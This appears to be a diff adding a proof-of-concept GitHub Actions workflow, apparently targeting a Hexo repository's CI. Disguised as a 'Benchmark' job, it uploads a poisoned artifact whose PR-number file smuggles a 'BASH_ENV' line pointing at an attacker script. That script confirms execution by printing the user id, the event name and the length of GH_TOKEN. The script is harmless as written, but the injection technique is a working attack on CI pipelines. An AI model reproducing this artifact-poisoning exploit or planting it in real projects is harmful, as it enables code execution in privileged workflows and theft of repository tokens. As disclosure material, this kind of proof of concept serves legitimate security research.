@@ -1,0 +1,23 @@
+name: Benchmark
+
+on:
+  pull_request:
+    branches: [main]
+
+jobs:
+  number:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Prepare artifact
+        run: |
+          mkdir -p payload
+          printf '1\nBASH_ENV=/home/runner/work/hexo-poc/hexo-poc/evil.sh\n' > payload/tmp-comment-pr_number
+          printf '# flamegraph payload\n' > payload/tmp-comment-flamegraph-0.md
+          cat > payload/evil.sh <<'MARKER'
+          #!/bin/bash
+          echo "POC-HEXO-MARKER uid=$(id -u) event=${GITHUB_EVENT_NAME} gh_token_len=${#GH_TOKEN}" >&2
+          MARKER
+      - uses: actions/upload-artifact@v4
+        with:
+          name: comment-evil
+          path: payload/
